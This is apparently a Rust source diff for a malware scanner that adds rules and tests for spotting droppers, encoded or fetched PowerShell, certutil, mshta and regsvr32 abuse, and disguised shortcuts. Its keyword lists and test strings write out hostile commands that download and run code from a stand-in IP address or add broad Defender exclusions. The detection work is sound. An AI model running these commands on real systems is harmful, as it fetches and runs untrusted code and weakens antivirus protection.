@@ -37,7 +37,7 @@ const RUNS: &[&str] = &[
     "-enc ", "-e ", "start \"\"", "start /b",
 ];
 
-fn finding(rule: &str, family: &str, vi: &str, en: &str) -> Finding {
+pub(crate) fn finding(rule: &str, family: &str, vi: &str, en: &str) -> Finding {
     Finding {
         rule: rule.into(),
         family: family.into(),
@@ -73,7 +73,10 @@ pub fn name_findings(name: &str) -> Vec<Finding> {
     let last = parts.next().unwrap_or("").trim();
     let before = parts.next().map(str::trim).unwrap_or("");
     let more = parts.next().is_some(); // at least name.doc.exe
-    if more && RUNS_EXT.contains(&last) && LOOKS_SAFE_EXT.contains(&before) {
+    // Code modules are named after what they handle ("iterator.zip.js"); only paperwork and pictures
+    // in front of .js are a disguise.
+    let module = last == "js" && matches!(before, "zip" | "rar" | "txt" | "mp3" | "mp4" | "gif");
+    if more && !module && RUNS_EXT.contains(&last) && LOOKS_SAFE_EXT.contains(&before) {
         out.push(finding(
             "builtin.name_double_extension",
             "disguise",
@@ -93,7 +96,9 @@ pub fn script_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
     let head = &bytes[..bytes.len().min(2 * 1024 * 1024)];
     let text = decode_text(head).to_ascii_lowercase();
     let runs = RUNS.iter().any(|k| text.contains(k));
-    if !runs {
+    // Only Windows Script Host runs a .js file on a double click, and only through its own objects.
+    // Bundled web and Node code says `eval(` and `atob(` all day and can do nothing there.
+    if !runs || (ext == "js" && !windows_script(&text)) {
         return Vec::new();
     }
     let mut out = Vec::new();
@@ -104,7 +109,7 @@ pub fn script_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
     // also needs one strong sign, and is skipped for big function libraries.
     let library = text.matches("function ").count() + text.matches("\nsub ").count() + text.matches("\nprivate sub ").count() >= 10
         || bytes.len() > 1024 * 1024;
-    if downloads && !library && strong_download_sign(&text) {
+    if downloads && !library && strong_download_sign(&text) && !only_official_sites(&text) {
         out.push(finding(
             "builtin.script_download_run",
             "script",
@@ -120,6 +125,32 @@ pub fn script_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
         ));
     }
     out
+}
+
+/// JavaScript that talks to Windows Script Host, or hides that it does (the names are then built from
+/// pieces, which web code has no reason to do with `ActiveXObject`).
+fn windows_script(text: &str) -> bool {
+    let has = |ks: &[&str]| ks.iter().any(|k| text.contains(k));
+    // Web libraries keep an ActiveXObject fallback for old Internet Explorer; Windows Script Host has
+    // no document, window or modules.
+    has(&["wscript."]) || (has(&["activexobject", "wscript", "getobject("]) && !has(&["document.", "window.", "navigator.", "module.exports", "export default", "export{", "export {"]))
+}
+
+/// Every address in the script belongs to a maker of common software: what IT scripts that install
+/// Chrome or .NET look like. Hosting anyone can upload to (GitHub, cloud storage) is not here.
+fn only_official_sites(text: &str) -> bool {
+    const SITES: &[&str] = &["google.com", "microsoft.com", "aka.ms", "windowsupdate.com", "mozilla.org", "python.org", "nodejs.org", "adobe.com", "visualstudio.com", "chocolatey.org"];
+    // Pages of these companies that carry other people's files.
+    const HOSTED: &[&str] = &["drive.google.com", "docs.google.com", "sites.google.com", "storage.google.com", "script.google.com", "marketplace.visualstudio.com"];
+    // Help text links anywhere, so a line that only prints or remarks, and fetches nothing, is left
+    // out. Every other address counts: one good address must not vouch for a bad one elsewhere.
+    let said = |l: &&str| {
+        let l = l.trim_start_matches([' ', '\t', '@']);
+        !(["echo ", "rem ", "::", "#", "//", "write-host "].iter().any(|p| l.starts_with(p)) && !l.contains(['&', '|', ';', '`', '$', '>']) && !DOWNLOADS.iter().any(|k| l.contains(k)))
+    };
+    let text = &text.lines().filter(said).collect::<Vec<_>>().join("\n");
+    let mut hosts = text.match_indices("://").map(|(i, _)| text[i + 3..].split(|c: char| !(c.is_ascii_alphanumeric() || c == '.' || c == '-')).next().unwrap_or("")).peekable();
+    hosts.peek().is_some() && hosts.all(|h| !HOSTED.contains(&h) && SITES.iter().any(|s| h == *s || h.strip_suffix(s).is_some_and(|r| r.ends_with('.'))))
 }
 
 /// Checks that do not need a "runs something" word: what the 22/12 measurement showed slipping
@@ -151,6 +182,49 @@ pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
         ));
     }
 
+    if let Some(f) = data_script(&ext, bytes, &text) {
+        out.push(f);
+    }
+
+    // Writes a file it carries and starts it.
+    let starts = any(&[".run", ".exec", "shellexecute"]);
+    if wsh && out.is_empty() && has("adodb.stream") && has("savetofile") && starts && !library {
+        out.push(finding(
+            "builtin.script_drop_run",
+            "script",
+            "Script tự ghi một tệp ra máy rồi chạy nó: cách mã độc thả phần chính của mình.",
+            "The script writes a file onto the computer and starts it: how malware drops its main part.",
+        ));
+    }
+
+    // PowerShell started by a script with the code on the line. With `-File` it is the common way to
+    // run a scheduled script without a window flashing up.
+    let ps_line = |l: &str| {
+        let l = l.replace(['"', '\''], " ");
+        let words: Vec<&str> = l.split_whitespace().collect();
+        l.contains("powershell")
+            && !words.iter().any(|w| matches!(*w, "-file" | "-f"))
+            && (encoded_command(&words) || words.iter().any(|w| matches!(w.trim_matches(['(', ')', ';', '|', '&']), "iex" | "invoke-expression" | "irm" | "iwr")) || l.contains("downloadstring"))
+    };
+    if wsh && out.is_empty() && starts && text.lines().any(ps_line) {
+        out.push(finding(
+            "builtin.script_starts_powershell",
+            "script",
+            "Script gọi PowerShell chạy mã lấy từ nơi khác hoặc mã bị giấu: cách mã độc khởi động.",
+            "The script starts PowerShell with code that is hidden or fetched from elsewhere: how malware starts.",
+        ));
+    }
+
+    // Instructions read from a blockchain contract, which nobody can take down ("EtherHiding").
+    if ext != "js" && has("eth_call") && has_web_address(&text) {
+        out.push(finding(
+            "builtin.script_blockchain_commands",
+            "script",
+            "Script lấy lệnh từ một hợp đồng trên blockchain: cách mã độc giữ máy chủ điều khiển không bị gỡ.",
+            "The script takes its instructions from a contract on a blockchain: how malware keeps its control server from being taken down.",
+        ));
+    }
+
     // Windows Script Host code assembled from character codes or one huge string before it runs.
     // In JavaScript, getObject and createObject are ordinary method names (storage clients, Babel).
     // Linters and compilers list ActiveXObject among the known globals without ever calling it.
@@ -164,12 +238,15 @@ pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
     let decodes = text.matches("fromcharcode").count() >= 5
         || chars.count() >= 20
         || text.matches("\\x").count() + text.matches("\\u00").count() >= 50;
-    let evals = any(&["eval(", "execute(", "execute ", "executeglobal", "new function(", "[\"eval\"]", ".run(", ".exec("]);
+    let evals = any(&["eval(", "execute(", "execute ", "executeglobal", "new function(", "[\"eval\"]", ".run(", ".exec(", ".run ", ".exec "]);
     let longest = text.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | ';' | '(' | ')' | ',')).map(str::len).max().unwrap_or(0);
     // A saved web page's libraries fall back to ActiveXObject for old Internet Explorer and carry
     // long tables of escapes; Windows Script Host has no document or window.
     let web_page = ext == "js" && !has("wscript.") && any(&["document.", "window.", "navigator."]);
-    if wsh && host_objects && !web_page && ((decodes && evals) || (longest >= 5_000 && evals)) && out.is_empty() {
+    // VBScript needs no object in sight to be hiding one: Execute(Chr(83) & Chr(101) ...).
+    let spelled_vbs = matches!(ext.as_str(), "vbs" | "vbe") && decodes && any(&["execute(", "execute ", "executeglobal", "eval("]);
+    let one_line = host_objects && text.lines().any(|l| l.len() >= 50_000);
+    if wsh && !web_page && (spelled_vbs || one_line || (host_objects && evals && (decodes || longest >= 5_000))) && out.is_empty() {
         out.push(finding(
             "builtin.script_hidden_host_code",
             "script",
@@ -202,13 +279,22 @@ pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
     }
 
     // Batch files that start hidden or encoded PowerShell, or abuse certutil and mshta to fetch code.
-    if matches!(ext.as_str(), "bat" | "cmd") && !library {
+    if matches!(ext.as_str(), "bat" | "cmd") {
         let line = |f: &dyn Fn(&str) -> bool| text.lines().any(f);
         let hidden_ps = line(&|l| l.contains("powershell") && hidden_powershell(l));
         let certutil = line(&|l| l.contains("certutil") && (l.contains("-decode") || (l.contains("-urlcache") && has_web_address(l))));
         // `mshta vbscript:...ShellExecute(...,"runas",...)` is how batch files ask for administrator rights.
         let mshta = line(&|l| l.contains("mshta") && !l.contains("runas") && (has_web_address(l) || l.contains("vbscript:") || l.contains("javascript:")));
-        if hidden_ps || certutil || mshta {
+        // `%x:~5,1%` picks one letter out of a variable: a few are normal, hundreds spell out a command.
+        if text.matches(":~").count() >= 200 && out.is_empty() {
+            out.push(finding(
+                "builtin.script_batch_spelled",
+                "script",
+                "Tệp lệnh ghép từng chữ cái thành câu lệnh để không ai đọc được: tệp bình thường không cần làm vậy.",
+                "The batch file spells its commands letter by letter so nobody can read them: ordinary files have no reason to.",
+            ));
+        }
+        if (hidden_ps || certutil || mshta) && out.is_empty() {
             out.push(finding(
                 "builtin.script_batch_launcher",
                 "script",
@@ -218,6 +304,45 @@ pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
         }
     }
     out
+}
+
+/// A script that is a wrapper around data: a program pasted behind a few lines of script, a file that
+/// is nearly all encoded text, one line nobody could have typed.
+fn data_script(ext: &str, bytes: &[u8], text: &str) -> Option<Finding> {
+    let hidden = |rule: &str| {
+        Some(finding(
+            rule,
+            "script",
+            "Gần như cả script là dữ liệu bị mã hoá chứ không phải lệnh: cách mã độc giấu chương trình bên trong.",
+            "Nearly all of the script is encoded data, not commands: how malware hides a program inside.",
+        ))
+    };
+    let size = bytes.len();
+    let utf16 = bytes.starts_with(&[0xFF, 0xFE]) || bytes.starts_with(&[0xFE, 0xFF]);
+    // Bytes that look like a packed program. Text, in any language, stays far below.
+    if size >= 50 * 1024 && !utf16 && ext != "js" && crate::pe::entropy(&bytes[..size.min(8 << 20)]) >= 7.5 {
+        return hidden("builtin.script_binary_inside");
+    }
+    let encoded = |b: &[u8]| {
+        let n = b.iter().filter(|c| c.is_ascii_alphanumeric() || matches!(c, b'+' | b'/' | b'=')).count();
+        n * 100 >= b.len() * 93
+    };
+    // Word lists and data tables are not scripts; a .js of data (a font, a map) never touches Windows.
+    let runs_on_windows = ext != "js" || windows_script(text);
+    if size >= 100 * 1024 && !utf16 && runs_on_windows && encoded(bytes) {
+        return hidden("builtin.script_encoded_payload");
+    }
+    // PowerShell pasted from a fake "verify you are human" page: one line, one endless word.
+    let word = text.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | ';' | '(' | ')' | ',')).map(str::len).max().unwrap_or(0);
+    let signature = text.contains("sig # begin signature block");
+    if matches!(ext, "ps1" | "psm1") && !signature && word >= 5_000 && word * 2 >= text.len() && text.lines().count() <= 20 {
+        return hidden("builtin.script_encoded_payload");
+    }
+    // Pictures in a web page's markup are long too.
+    if ext == "hta" && word >= 1_500 && !text.contains("data:image") && !text.contains("data:font") {
+        return hidden("builtin.script_encoded_payload");
+    }
+    None
 }
 
 /// One line that adds a Defender exclusion for a place any program can write to, a whole drive, or
@@ -243,15 +368,92 @@ fn broad_defender_exclusion(line: &str) -> bool {
     })
 }
 
+/// A command an installer runs. Setup programs start hidden PowerShell with a script file, change
+/// the firewall and open a web page at the end; none of that counts. Code that is encoded on the
+/// line, or fetched from the web and run, does.
+pub(crate) fn installer_command(line: &str) -> Vec<Finding> {
+    let line = clip(line, 64 * 1024);
+    let l = line.to_ascii_lowercase();
+    // The programs that can fetch and run, as words of the command: product names and web pages in an
+    // installer's properties are full of "http", "curl" and "-e".
+    let words: Vec<&str> = line.split(|c: char| c.is_whitespace() || matches!(c, '&' | '|' | ';' | '(' | ')')).filter(|w| !w.is_empty()).map(|w| w.trim_matches(['"', '\''])).collect();
+    let calls = |tools: &[&str]| words.iter().any(|w| {
+        let w = w.rsplit(['\\', '/']).next().unwrap_or(w).to_ascii_lowercase();
+        tools.contains(&w.strip_suffix(".exe").unwrap_or(&w))
+    });
+    let encoded = calls(&["powershell", "pwsh"]) && words.windows(2).any(|w| {
+        let flag = w[0].to_ascii_lowercase();
+        matches!(flag.as_str(), "-e" | "-ec" | "-enc" | "-encodedcommand" | "/enc" | "/e") && decode_command(w[1]).is_some_and(|script| hidden_script(&script))
+    });
+    let web = has_web_address(&l) && !only_official_sites(&l);
+    let fetches = web && strong_download_sign(&l)
+        && ((calls(&["powershell", "pwsh"]) && ["downloadstring", "downloadfile", "downloaddata", "invoke-webrequest", "invoke-restmethod", "iwr ", "irm ", "start-bitstransfer"].iter().any(|k| l.contains(k)))
+            || (calls(&["curl", "wget", "bitsadmin"]) && words.iter().rposition(|w| w.to_ascii_lowercase().starts_with("http") || w.to_ascii_lowercase().contains("=http")) > words.iter().position(|w| ["curl", "wget", "bitsadmin"].iter().any(|t| w.to_ascii_lowercase().trim_end_matches(".exe").ends_with(t))))
+            || (calls(&["certutil"]) && l.contains("urlcache")));
+    let page = calls(&["mshta"]) && web;
+    if !(encoded || fetches || page) {
+        return Vec::new();
+    }
+    vec![finding(
+        "builtin.installer_fetches_code",
+        "script",
+        "Lệnh này lấy mã từ Internet hoặc chạy mã bị giấu: trình cài đặt bình thường không cần làm vậy.",
+        "The command fetches code from the internet or runs code that is hidden: an ordinary installer has no need to.",
+    )]
+}
+
+/// The script behind PowerShell's `-EncodedCommand`: base64 of UTF-16 text. `None` for a word that is
+/// something else: every other byte of a script is zero, of other data one in 256 is.
+fn decode_command(w: &str) -> Option<String> {
+    let value = |c: u8| b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/".iter().position(|&x| x == c).map(|p| p as u32);
+    let mut sixes = w.trim_end_matches('=').bytes().map(value).collect::<Option<Vec<u32>>>().filter(|s| s.len() >= 16)?;
+    sixes.resize(sixes.len().next_multiple_of(4), 0);
+    let bytes: Vec<u8> = sixes.as_chunks::<4>().0.iter().flat_map(|c| (c[0] << 18 | c[1] << 12 | c[2] << 6 | c[3]).to_be_bytes().into_iter().skip(1)).collect();
+    let units: Vec<u16> = bytes.as_chunks::<2>().0.iter().map(|c| u16::from_le_bytes(*c)).collect();
+    let plain = units.iter().filter(|&&u| u < 256).count();
+    (plain * 10 >= units.len() * 3).then(|| String::from_utf16_lossy(&units))
+}
+
+/// Whether a decoded script is hidden for a reason. Installers encode ordinary clean-up scripts only
+/// to get them through the command line in one piece; this asks for what nobody does in the open:
+/// fetching, running text, loading code into memory, silencing Defender, or hiding once more.
+fn hidden_script(script: &str) -> bool {
+    let s = script.to_lowercase();
+    let words = [
+        "invoke-expression", "frombase64string", "-encodedcommand", "reflection.assembly", "assembly]::load", "add-mppreference", "set-mppreference",
+        "tcpclient", "virtualalloc", "getdelegateforfunctionpointer", "[char]", "mshta", "scriptblock]::create", "-join''", "-join ''",
+    ];
+    let runs_text = s.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| matches!(w, "iex" | "irm" | "iwr"));
+    // Names cut in pieces so that no scanner reads them: 'i'+'ex', i`e`x, "{1}{0}"-f'ex','i'.
+    let shuffled = s.match_indices("}{").any(|(i, _)| {
+        let digit = |at: Option<&u8>| at.filter(|c| c.is_ascii_digit()).copied();
+        matches!((digit(s.as_bytes().get(i.wrapping_sub(1))), digit(s.as_bytes().get(i + 2))), (Some(a), Some(b)) if a > b)
+    });
+    let cut = shuffled || s.matches("'+'").count() >= 3 || s.matches('`').count() >= 10;
+    // Whatever fetches it: an address nobody was shown, or a program on a computer without a name.
+    let web = has_web_address(&s) && !only_official_sites(&s);
+    let share = s.match_indices("\\\\").any(|(i, _)| {
+        let host = s[i + 2..].split(['\\', '\'', '"', ' ', '@']).next().unwrap_or("");
+        host.split('.').count() == 4 && host.split('.').all(|p| p.parse::<u8>().is_ok())
+    });
+    let fetches = DOWNLOADS.iter().any(|k| s.contains(k)) && !(has_web_address(&s) && !web);
+    runs_text || cut || web || share || fetches || words.iter().any(|w| s.contains(w))
+}
+
+/// `-enc` and its short forms followed by base64.
+fn encoded_command(words: &[&str]) -> bool {
+    words.windows(2).any(|w| {
+        matches!(w[0], "-e" | "-ec" | "-enc" | "-encodedcommand" | "/enc" | "/e")
+            && w[1].len() >= 16
+            && w[1].bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'='))
+    })
+}
+
 /// One batch line that starts PowerShell out of sight with the code on the line itself, or with it
 /// encoded. A hidden window with `-File` is how scheduled admin scripts run.
 fn hidden_powershell(line: &str) -> bool {
     let words: Vec<&str> = line.split_whitespace().map(|w| w.trim_matches(['"', '\''])).collect();
-    let encoded = words.windows(2).any(|w| {
-        matches!(w[0], "-e" | "-ec" | "-enc" | "-encodedcommand" | "/enc" | "/e")
-            && w[1].len() >= 16
-            && w[1].bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'='))
-    });
+    let encoded = encoded_command(&words);
     let hidden = words.windows(2).any(|w| w[1].starts_with("hidden") && ["-w", "-win", "-windowstyle", "/w"].contains(&w[0]));
     let from_file = words.iter().any(|w| matches!(*w, "-file" | "-f" | "/file"));
     encoded || (hidden && !from_file)
@@ -261,15 +463,18 @@ fn hidden_powershell(line: &str) -> bool {
 /// (IEX / eval of the response), fetches from a bare IP address, fetches a program file directly,
 /// or drops into a temp or public folder and starts it there, or hides its window.
 fn strong_download_sign(text: &str) -> bool {
+    // An address longer than this is none, and looking for its end from every "http" of a crafted
+    // file would be quadratic.
+    let from = |i: usize| clip(&text[i..], 2048);
     let runs_fetched = (text.contains("downloadstring") || text.contains("responsetext") || text.contains("invoke-restmethod") || text.contains("irm "))
         && ["iex", "invoke-expression", "eval(", "execute(", "executeglobal"].iter().any(|k| text.contains(k));
     let bare_ip = text.match_indices("http").any(|(i, _)| {
-        let rest = &text[i..];
+        let rest = from(i);
         let host = rest.split("://").nth(1).unwrap_or("").split(['/', ':', '"', '\'', ' ', ')']).next().unwrap_or("");
         host.split('.').count() == 4 && host.split('.').all(|p| !p.is_empty() && p.len() <= 3 && p.bytes().all(|b| b.is_ascii_digit()))
     });
     let program_url = text.match_indices("http").any(|(i, _)| {
-        let url = text[i..].split(['"', '\'', ' ', ')', '\n', '\r', '<']).next().unwrap_or("");
+        let url = from(i).split(['"', '\'', ' ', ')', '\n', '\r', '<']).next().unwrap_or("");
         ["exe", "scr", "dll", "hta", "vbs", "js", "ps1", "bat", "cmd", "msi", "jar"].iter().any(|e| url.ends_with(&format!(".{e}")))
     });
     let drops = ["%temp%", "$env:temp", "%appdata%", "$env:appdata", "\\users\\public", "%public%", "getspecialfolder(2)", "c:\\programdata"].iter().any(|k| text.contains(k));
@@ -308,6 +513,10 @@ fn decode_text(b: &[u8]) -> String {
         return utf16(rest, false);
     }
     b.iter().map(|&c| c as char).collect()
+}
+
+fn clip(s: &str, max: usize) -> &str {
+    &s[..s.floor_char_boundary(max)]
 }
 
 /// Internet shortcuts (.url) that open a program from a network share or another computer.
@@ -395,6 +604,19 @@ pub fn parse_lnk(b: &[u8]) -> Option<Lnk> {
     // NAME, RELATIVE_PATH, WORKING_DIR, ARGUMENTS, ICON_LOCATION
     target.push(' ');
     target.push_str(&strings[1]);
+    // Extra data blocks: one may name the target again, with %variables%. Shortcuts that hide what
+    // they start fill in nothing else.
+    for _ in 0..32 {
+        let Some(size) = u32_at(pos).filter(|&s| s >= 8) else { break };
+        if u32_at(pos + 4) == Some(0xA000_0001)
+            && let Some(wide) = b.get(pos + 8 + 260..pos + 8 + 260 + 520)
+        {
+            let units: Vec<u16> = wide.as_chunks::<2>().0.iter().map(|c| u16::from_le_bytes(*c)).take_while(|&c| c != 0).collect();
+            target.push(' ');
+            target.push_str(&String::from_utf16_lossy(&units));
+        }
+        pos = pos.saturating_add(size);
+    }
     Some(Lnk { target: target.trim().to_string(), arguments: strings[3].clone() })
 }
 
@@ -435,11 +657,22 @@ pub fn lnk_findings(bytes: &[u8]) -> Vec<Finding> {
     let Some(l) = parse_lnk(bytes) else { return Vec::new() };
     let target = l.target.to_ascii_lowercase();
     let args = l.arguments.to_ascii_lowercase();
-    let host = SCRIPT_HOSTS.iter().any(|h| target.contains(h) || args.starts_with(h));
-    if !host {
+    let direct = SCRIPT_HOSTS.iter().any(|h| target.contains(h) || args.starts_with(h));
+    // Another program asked to start the command processor (forfiles, pcalua, explorer...).
+    let through = !direct && ["cmd /c", "cmd.exe /c", "powershell", "mshta "].iter().any(|k| args.contains(k));
+    if !direct && !through {
         return Vec::new();
     }
-    let sneaky = has_web_address(&args)
+    // A library or script opened straight from another computer.
+    // Offices do start programs from their own server, so those count only from a bare IP address.
+    let share = args.split([' ', '"', '\'', ',']).filter_map(|w| w.strip_prefix("\\\\")).any(|w| {
+        let ends = |list: &[&str]| list.iter().any(|e| w.ends_with(e));
+        let ip = w.split(['\\', '@']).next().is_some_and(|h| h.split('.').count() == 4 && h.split('.').all(|p| p.parse::<u8>().is_ok()));
+        ends(&[".dll", ".cpl", ".js", ".vbs", ".hta"]) || (ip && ends(&[".exe", ".bat", ".cmd", ".ps1"]))
+    });
+    let sneaky = through
+        || share
+        || has_web_address(&args)
         || ["-enc", "-encodedcommand", "-w hidden", "-windowstyle hidden", "-nop", "frombase64string", "iex", "invoke-expression", "downloadstring"]
             .iter()
             .any(|k| args.contains(k))
@@ -509,6 +742,148 @@ pub(crate) mod tests {
         put(relative); // RELATIVE_PATH (0x08)
         put(args); // ARGUMENTS (0x20)
         b
+    }
+
+    #[test]
+    fn scripts_that_are_mostly_data() {
+        let shapes = |name: &str, b: &[u8]| rules(script_shape_findings(name, b));
+        let base64 = |n: usize| -> String { crate::pe::tests::random(n, 11).iter().map(|b| b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"[(b & 63) as usize] as char).collect() };
+        let wrapped = base64(150_000).as_bytes().chunks(200).map(|l| String::from_utf8_lossy(l).into_owned()).collect::<Vec<_>>().join("\r\n");
+        // Megabytes of base64 around two lines of script.
+        assert_eq!(shapes("a.vbs", format!("Set s = CreateObject(\"WScript.Shell\")\r\n{wrapped}").as_bytes()), ["builtin.script_encoded_payload"]);
+        assert_eq!(shapes("a.bat", format!("@echo off\r\n{wrapped}").as_bytes()), ["builtin.script_encoded_payload"]);
+        // A .js of data that never touches Windows (an embedded font).
+        assert!(shapes("font.js", format!("export default '{}'", base64(150_000)).as_bytes()).is_empty());
+        // A program pasted behind a batch header.
+        let mut b = b"@echo off\r\nstart \"\" mshta\r\n".to_vec();
+        b.extend(crate::pe::tests::random(80_000, 4));
+        assert_eq!(shapes("a.bat", &b), ["builtin.script_binary_inside"]);
+        // One line, one endless word; a signed module's certificate is many short ones.
+        assert_eq!(shapes("a.ps1", format!("$a='{}';&($x)", base64(5_500)).as_bytes()), ["builtin.script_encoded_payload"]);
+        assert!(shapes("a.ps1", format!("Write-Host hi\n# SIG # Begin signature block\n# {}", base64(6_000)).as_bytes()).is_empty());
+        assert_eq!(shapes("a.hta", format!("<script>x('{}')</script>", base64(2_000)).as_bytes()), ["builtin.script_encoded_payload"]);
+        assert!(shapes("a.hta", format!("<img src=\"data:image/png;base64,{}\">", base64(9_000)).as_bytes()).is_empty());
+    }
+
+    #[test]
+    fn hidden_vbscript_and_long_lines() {
+        let shapes = |name: &str, b: &str| rules(script_shape_findings(name, b.as_bytes()));
+        let spelled: String = (0..40).map(|i| format!("Chr({}) & ", 65 + i % 26)).collect();
+        assert_eq!(shapes("a.vbs", &format!("Execute({spelled}\"\")")), ["builtin.script_hidden_host_code"]);
+        let long = format!("var a=new ActiveXObject('Scripting.FileSystemObject');{}", "b(1,2);".repeat(9_000));
+        assert_eq!(shapes("a.js", &long), ["builtin.script_hidden_host_code"]);
+        // Minified web code is one long line as well.
+        assert!(shapes("a.js", &format!("window.x=1;{}", "b(1,2);".repeat(9_000))).is_empty());
+        let letters = "%a:~5,1%%a:~9,1%".repeat(120);
+        assert_eq!(shapes("a.bat", &letters), ["builtin.script_batch_spelled"]);
+        assert!(shapes("ngay.bat", "set d=%date:~0,2%-%date:~3,2%-%date:~6,4%\r\nmkdir D:\\Backup\\%d%").is_empty());
+    }
+
+    #[test]
+    fn scripts_that_drop_or_start_powershell() {
+        let shapes = |name: &str, b: &str| rules(script_shape_findings(name, b.as_bytes()));
+        let drop = "Set s = CreateObject(\"ADODB.Stream\"): s.Write x: s.SaveToFile p, 2: CreateObject(\"WScript.Shell\").Run p";
+        assert_eq!(shapes("a.vbs", drop), ["builtin.script_drop_run"]);
+        let start = |c: &str| format!("CreateObject(\"WScript.Shell\").Run \"powershell -ExecutionPolicy Bypass {c}\", 0");
+        assert_eq!(shapes("a.vbs", &start("-Command iex (cat C:\\Users\\Public\\a.txt)")), ["builtin.script_starts_powershell"]);
+        assert!(shapes("a.vbs", &start("-File C:\\Scripts\\backup.ps1")).is_empty());
+        let eth = "$r = Invoke-RestMethod https://bsc.example -Body '{\"method\":\"eth_call\"}'";
+        assert_eq!(shapes("a.ps1", eth), ["builtin.script_blockchain_commands"]);
+    }
+
+    #[test]
+    fn installing_from_the_makers_site_is_not_a_dropper() {
+        let ps = |url: &str| format!("$m = \"$env:TEMP\\a.msi\"\nInvoke-WebRequest -Uri '{url}' -OutFile $m\nStart-Process msiexec -ArgumentList \"/i $m /quiet\" -Wait\niex \"$m\"");
+        assert!(script_findings("chrome.ps1", ps("https://dl.google.com/tag/s/dl/chrome/install/googlechromestandaloneenterprise64.msi").as_bytes()).is_empty());
+        for bad in ["https://dl.google.com.evil.example/a.msi", "https://notgoogle.com/a.msi", "https://drive.google.com/a.msi", "https://raw.githubusercontent.com/a/b/a.msi"] {
+            assert_eq!(rules(script_findings("a.ps1", ps(bad).as_bytes())), ["builtin.script_download_run"], "{bad}");
+        }
+        // Node.js ships this one: links to help pages, one download from the package manager's own site.
+        let node = "echo See https://github.com/nodejs/node-gyp#on-windows\r\n\"%SystemRoot%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -ExecutionPolicy Bypass -Command iex ((New-Object Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))\r\n";
+        assert!(script_findings("install_tools.bat", node.as_bytes()).is_empty());
+        let hidden = format!("$u='http://203.0.113.9/a.ps1'\niex (New-Object Net.WebClient).DownloadString($u)\n{node}");
+        assert_eq!(rules(script_findings("a.ps1", hidden.as_bytes())), ["builtin.script_download_run"]);
+        // An official address in a comment vouches for nothing.
+        for bad in ["$u='http://203.0.113.9/a.ps1'\niex (New-Object Net.WebClient).DownloadString($u) # https://www.microsoft.com", "# https://www.microsoft.com\niex (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')"] {
+            assert_eq!(rules(script_findings("a.ps1", bad.as_bytes())), ["builtin.script_download_run"], "{bad}");
+        }
+        for bad in [
+            "cmd.exe /c cd %TEMP%&powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+            "cmd.exe /c cd %TEMP%&powershell.exe -w hidden -c \"iex (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')\"",
+            "cmd.exe /c cd %TEMP%&&curl -o a.exe http://203.0.113.9/a.exe&&cmd /c a.exe",
+            "cmd.exe /c cd c:\\&mshta http://203.0.113.9/a.hta",
+            "cmd.exe /c curl -o a.exe --url=http://203.0.113.9/a.exe",
+        ] {
+            assert_eq!(rules(installer_command(bad)), ["builtin.installer_fetches_code"], "{bad}");
+        }
+        // Encoded commands are judged by what they say (MobaXterm's installer cleans up after itself so).
+        let encode = |script: &str| {
+            let b: Vec<u8> = script.encode_utf16().flat_map(u16::to_le_bytes).collect();
+            let digits = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+            let text: String = b.chunks(3).flat_map(|c| {
+                let v = u32::from(c[0]) << 16 | u32::from(*c.get(1).unwrap_or(&0)) << 8 | u32::from(*c.get(2).unwrap_or(&0));
+                (0..4).map(move |i| if i <= c.len() { digits[(v >> (18 - 6 * i) & 63) as usize] as char } else { '=' })
+            }).collect();
+            format!("\"C:\\Windows\\System32\\powershell.exe\" -NoProfile -ExecutionPolicy Bypass -EncodedCommand {text}")
+        };
+        let cleanup = "$ErrorActionPreference = 'Stop'\nfunction Log($msg) { Write-Output ('cleanup: ' + $msg) }\n$d = [Environment]::GetFolderPath('CommonApplicationData')\nif (Test-Path $d) { Remove-Item (Join-Path $d 'App') -Recurse }";
+        assert!(installer_command(&encode(cleanup)).is_empty());
+        assert!(installer_command(&encode("Write-Output 'Please confirm the folder {0}{1}'; Remove-Item C:\\ProgramData\\App")).is_empty());
+        for bad in ["$c = New-Object Net.WebClient; $c.DownloadFile('http://203.0.113.9/a.exe', 'a.exe')", "# dọn dẹp thư mục tạm\niex $env:X", "Add-MpPreference -ExclusionPath C:\\",
+            "msiexec /i http://203.0.113.9/a.msi /qn",
+            "regsvr32 /s /n /u /i:http://203.0.113.9/a.sct scrobj.dll",
+            "$r=[Net.WebRequest]::Create('http://203.0.113.9/a').GetResponse(); &([scriptblock]::Create($t))",
+            "$c=New-Object System.Net.Http.HttpClient; $b=$c.GetByteArrayAsync('http://203.0.113.9/a.exe').Result; Start-Process a.exe",
+            "Start-Process '\\\\203.0.113.9\\share\\a.exe'",
+            "&($env:ComSpec[4,26,25]-join'') ((New-Object (\"{1}{0}\"-f'.WebClient','Net')))",
+            "&('i'+'e'+'x'+'') $a"] {
+            assert_eq!(rules(installer_command(&encode(bad))), ["builtin.installer_fetches_code"], "{bad}");
+        }
+        for ok in ["MobaXterm.exe -e http://curl.example/page \"curl support\" cmd /c start", "powershell.exe -e C:\\ProgramFilesAppSetup", "msiexec /i a.msi HOMEPAGE=http://a.example/x.exe curl "] {
+            assert!(installer_command(ok).is_empty(), "{ok}");
+        }
+        assert!(name_findings("esnext.iterator.zip.js").is_empty());
